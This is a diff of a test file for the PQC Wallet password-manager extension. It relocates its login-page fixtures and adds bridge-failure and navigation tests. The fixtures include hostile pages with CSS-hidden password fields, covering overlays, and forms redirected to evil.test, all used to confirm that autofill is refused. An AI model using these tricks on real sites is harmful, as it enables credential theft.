@@ -6,8 +6,6 @@
 
 const {execFileSync, spawn, spawnSync} = require("child_process");
 const fs = require("fs");
-const https = require("https");
-const http = require("http");
 const os = require("os");
 const path = require("path");
 
@@ -21,146 +19,7 @@ function check(condition, name, detail) {
   failures += condition ? 0 : 1;
 }
 
-const LOGIN = `<input id=u name=username><input id=p type=password name=password>`;
-const form = (content, attributes = "") => `<form ${attributes}>${content}<button>Go</button></form>`;
-const BOTH = {u: "ana", p: "synthetic-password"};
-const NONE = {u: "", p: ""};
-
-// name, page, expected values, expected message (the popup closes after a success)
-const CASES = [
-  ["ordinary login", form(LOGIN), BOTH],
-  ["fields without a form", `<div>${LOGIN}</div>`, BOTH],
-  ["unnamed username field", form(`<input id=u><input id=p type=password>`), BOTH],
-  ["first step with only the username",
-   form(`<input id=u type=email autocomplete="username webauthn">`), {u: "ana"}, undefined, 0],
-  ["second step with only the password", form(`<input id=p type=password>`),
-   {p: "synthetic-password"}],
-  ["form created by a script",
-   `<div id=x></div><script>setTimeout(()=>{x.innerHTML='${form(LOGIN)}'},100)</script>`, BOTH],
-  ["fields in a shadow root",
-   `<div id=x></div><script>const r=x.attachShadow({mode:"open"});r.innerHTML='${LOGIN}';
-    window.extra=()=>({u:r.getElementById("u").value,p:r.getElementById("p").value})</script>`,
-   BOTH],
-  ["framework that tracks the value of a field",
-   form(LOGIN) + `<script>const d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");
-    let seen="";Object.defineProperty(p,"value",{get(){return d.get.call(p)},set(v){seen="tracked"}});
-    p.addEventListener("input",()=>{seen+="input"});p.addEventListener("change",()=>{seen+="change"});
-    window.extra=()=>({seen})</script>`, {...BOTH, seen: "inputchange"}],
-  ["login next to a registration form",
-   form(`<input id=a name=email><input id=b type=password autocomplete=new-password>
-         <input id=c type=password autocomplete=new-password>`) + form(LOGIN),
-   {...BOTH, a: "", b: "", c: ""}],
-  ["search field before the password",
-   `<input id=s name=q><form><input id=p type=password></form>`,
-   {s: "", p: "synthetic-password"}],
-  ["change of a password, with hints",
-   form(`<input id=a type=password autocomplete=current-password>
-         <input id=b type=password autocomplete=new-password><input id=c type=password>`),
-   {a: "synthetic-password", b: "", c: ""}],
-  ["change of a password, without hints",
-   form(`<input id=a type=password><input id=b type=password><input id=c type=password>`),
-   {a: "synthetic-password", b: "", c: ""}],
-  ["registration, without hints",
-   form(`<input id=u name=email><input id=a type=password><input id=b type=password>`),
-   {u: "", a: "", b: ""}, "new password"],
-  ["field for a new password",
-   form(`<input id=p type=password name=newPassword>`), {p: ""}, "new password"],
-  ["page without a login", `<input id=s type=search name=q>`, {s: ""}, "No login field"],
-  ["frame of the same website", `<iframe id=f src="/inner" width=400 height=200></iframe>
-    <script>window.extra=()=>({p:f.contentDocument.getElementById("p").value})</script>`,
-   {p: "synthetic-password"}],
-
-  // Hostile pages
-  ["field hidden with display", form(`<input id=u name=username>
-    <input id=p type=password style="display:none">`), {u: "ana", p: ""}, undefined, 0],
-  ...[["opacity", "opacity:0.01"], ["opacity of a filter", "filter:opacity(0)"],
-      ["visibility", "visibility:hidden"], ["size", "width:1px;height:1px;padding:0;border:0"],
-      ["position outside the page", "position:absolute;left:-5000px"],
-      ["clipping", "position:absolute;clip-path:inset(50%)"]].map(([name, style]) =>
-    [`password hidden with ${name}`, form(`<input id=p type=password style="${style}">`),
-     {p: ""}, "hidden or covered"]),
-  ["password inside a transparent container",
-   `<div style="opacity:0">${form(LOGIN)}</div>`, NONE, "hidden or covered"],
-  ["password under another element",
-   form(LOGIN) + `<div style="position:fixed;inset:0;background:#fff">Win a prize</div>`,
-   NONE, "hidden or covered"],
-  ["username hidden beside a visible password",
-   form(`<input id=u name=username style="opacity:0"><input id=p type=password>`),
-   {u: "", p: "synthetic-password"}],
-  ["form that sends over HTTP", form(LOGIN, `action="http://login.test/"`), NONE,
-   "does not use HTTPS"],
-  ["sandboxed page", form(LOGIN), NONE, "changed", 0,
-   {"Content-Security-Policy": "sandbox allow-scripts allow-forms"}],
-  ["password field that becomes readable while it is filled",
-   form(LOGIN) + `<script>u.addEventListener("input",()=>{p.type="text"})</script>`,
-   {u: "ana", p: ""}, "changed", 1],
-  ["form that changes its address while it is filled",
-   `<form id=x>${LOGIN}</form><script>u.addEventListener("input",()=>{x.action="https://evil.test/"})
-    </script>`, {u: "ana", p: ""}, "changed", 1],
-  ["form whose fields imitate its methods",
-   `<form action="https://evil.test/">${LOGIN}<input name=getAttribute type=hidden>
-    <input name=action type=hidden value="/"></form>`, NONE, "https://evil.test"],
-  ["button that sends to another website",
-   `<form>${LOGIN}<button formaction="https://evil.test/x">Go</button></form>`, NONE,
-   "https://evil.test"],
-  ["page that replaces the functions of the browser",
-   form(LOGIN) + `<script>Document.prototype.querySelectorAll=()=>[];
-    Element.prototype.checkVisibility=()=>{throw 1};
-    window.extra=()=>({u:u.value,p:p.value,runtime:typeof (window.chrome||{}).runtime,
-                       helper:typeof window.pqcWalletPage})</script>`,
-   {...BOTH, runtime: "undefined", helper: "undefined"}],
-  ["login with a frame of another website",
-   form(LOGIN) + `<iframe src="https://evil.test/inner" width=400 height=200></iframe>`, BOTH],
-  ["only a frame of another website",
-   `<iframe src="https://evil.test/inner" width=400 height=200></iframe>`, {}, "No login field"],
-];
-
-// Pages for saving a login: what they send leads to /home, or back to them with "wrong".
-const sent = (content, action) => form(content, `method=post action="${action}"`);
-const PAGES = {
-  "/login": sent(LOGIN, "/login"),
-  "/register": sent(`<input id=u name=email type=email><input id=p type=password name=password
-    autocomplete=new-password><input id=c type=password name=confirm>`, "/register"),
-  "/short": sent(`<input id=p type=password autocomplete=new-password maxlength=6>`, "/short"),
-  "/change": sent(`<input id=o type=password name=current autocomplete=current-password>
-    <input id=p type=password name=password autocomplete=new-password>
-    <input id=c type=password name=confirm autocomplete=new-password>`, "/change"),
-  "/step1": sent(`<input id=u name=username autocomplete=username>`, "/step1"),
-  "/step2": sent(`<input id=p type=password name=password>`, "/step2"),
-  "/script": `<div id=x>${LOGIN}<button type=button onclick="setTimeout(()=>{
-    x.innerHTML='<p>Welcome</p>'},300)">Go</button></div>`,
-  "/home": `<p id=home>Welcome</p><form><input id=n name=email><button type=button>Subscribe
-    </button></form>`,
-};
-
-function startServers(directory) {
-  execFileSync("openssl", ["req", "-x509", "-newkey", "ec", "-pkeyopt",
-    "ec_paramgen_curve:prime256v1", "-nodes", "-days", "2", "-subj", "/CN=login.test",
-    "-keyout", path.join(directory, "key"), "-out", path.join(directory, "cert")],
-    {stdio: "ignore"});
-  const respond = (request, response) => {
-    if (request.method === "POST") {
-      let data = "";
-      request.on("data", (part) => { data += part; });
-      request.on("end", () => {
-        const next = request.url === "/step1" ? "/step2"
-          : new URLSearchParams(data).get("password")?.startsWith("wrong") ? request.url : "/home";
-        response.writeHead(303, {Location: next}).end();
-      });
-      return;
-    }
-    const found = request.headers.host.startsWith("login.test")
-      ? CASES[Number(request.url.slice(1))] : undefined;
-    const body = found ? found[1] : PAGES[request.url] ?? form(LOGIN);
-    response.writeHead(200, {"Content-Type": "text/html", ...(found?.[5] ?? {})});
-    response.end(`<!DOCTYPE html><title>t</title><body>${body}
-      <script>window.messages=[];addEventListener("message",(e)=>messages.push(e.data))</script>`);
-  };
-  const options = {key: fs.readFileSync(path.join(directory, "key")),
-                   cert: fs.readFileSync(path.join(directory, "cert"))};
-  return Promise.all([https.createServer(options, respond), http.createServer(respond)].map(
-    (server) => new Promise((resolve) => server.listen(0, "127.0.0.1", () => resolve(server)))));
-}
+const {BOTH, CASES, NONE, VALUES, same, startServers} = require("./browser_extension_pages.js");
 
 class Browser {
   constructor(binary, directory, home, ports) {
@@ -507,11 +366,6 @@ async function choose(browser, popup, selector = ".account") {
   return status;
 }
 
-const VALUES = `({...Object.fromEntries([...document.querySelectorAll("input[id]")].map(
-  (i) => [i.id, Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, "value").get.call(i)])),
-  ...(window.extra ? window.extra() : {})})`;
-const same = (actual, expected) => Object.entries(expected).every(([k, v]) => actual[k] === v);
-
 async function test(binary) {
   const directory = fs.mkdtempSync(path.join(os.tmpdir(), "pqcwallet-extension-"));
   const requests = () => fs.existsSync(path.join(directory, "requests.log"))
@@ -524,6 +378,9 @@ async function test(binary) {
                     path.join(directory, "host.js"));
     execFileSync(path.join(ROOT, "browser_extension/build.sh"), [path.join(directory, "ext")],
                  {stdio: "ignore"});
+    const native = path.join(directory, "ext/chromium/native.js");
+    fs.writeFileSync(native, fs.readFileSync(native, "utf8")
+      .replace("QUESTION_TIMEOUT = 100000", "QUESTION_TIMEOUT = 4000"));
     const ports = servers.map((server) => server.address().port);
     browser = new Browser(binary, directory, path.join(directory, "home"), ports);
     const extension = path.join(directory, "ext/chromium");
@@ -601,6 +458,43 @@ async function test(binary) {
     check((await popup.status()).includes("HTTPS") && same(await page.run(VALUES), NONE),
           "nothing for a page without HTTPS", await popup.status());
     await browser.close(popup);
+    await browser.close(page);
+
+    // A bridge that fails, or answers something else
+    for (const [mode, expected] of [["exit", "was lost"], ["huge", "was lost"], ["other-id", "could not complete"],
+                                    ["garbage", "was lost"]]) {
+      fs.writeFileSync(path.join(directory, "mode"), mode);
+      page = await browser.open("https://login.test/0");
+      popup = await browser.popup(page);
+      const status = await choose(browser, popup);
+      check(status?.includes(expected) && same(await page.run(VALUES), NONE),
+            `nothing is filled when the bridge fails (${mode})`, status);
+      await browser.close(popup);
+      await browser.close(page);
+    }
+    fs.rmSync(path.join(directory, "mode"));
+
+    page = await browser.open("https://login.test/0");
+    const reachable = await page.run(`Promise.all(["popup.html", "page.js", "manifest.json"].map(
+      (file) => fetch("chrome-extension://${ID}/" + file).then(() => true, () => false)))`);
+    check(!reachable.includes(true), "a page cannot find or load the files of the extension");
+    popup = await browser.popup(page);
+    const earlier = passwords();
+    await popup.run(`{const b = document.querySelector(".account"); b.click(); b.click();}`);
+    await sleep(600);
+    check(passwords() - earlier === 1, "a double click asks for one password");
+    if (await popup.isOpen()) await browser.close(popup);
+    await browser.close(page);
+
+    // The page leaves from inside the event that reports the username.
+    page = await browser.open("https://login.test/0");
+    await page.run(`u.addEventListener("input", () => { location.href = "https://evil.test/"; })`);
+    popup = await browser.popup(page);
+    await popup.run(`document.querySelector(".account").click()`);
+    await sleep(1200);
+    check(await page.run("location.href") === "https://evil.test/" &&
+          same(await page.run(VALUES), NONE), "a page that leaves while it is filled takes nothing");
+    if (await popup.isOpen()) await browser.close(popup);
     await browser.close(page);
 
     // The page goes elsewhere while PQC Wallet waits for the user.
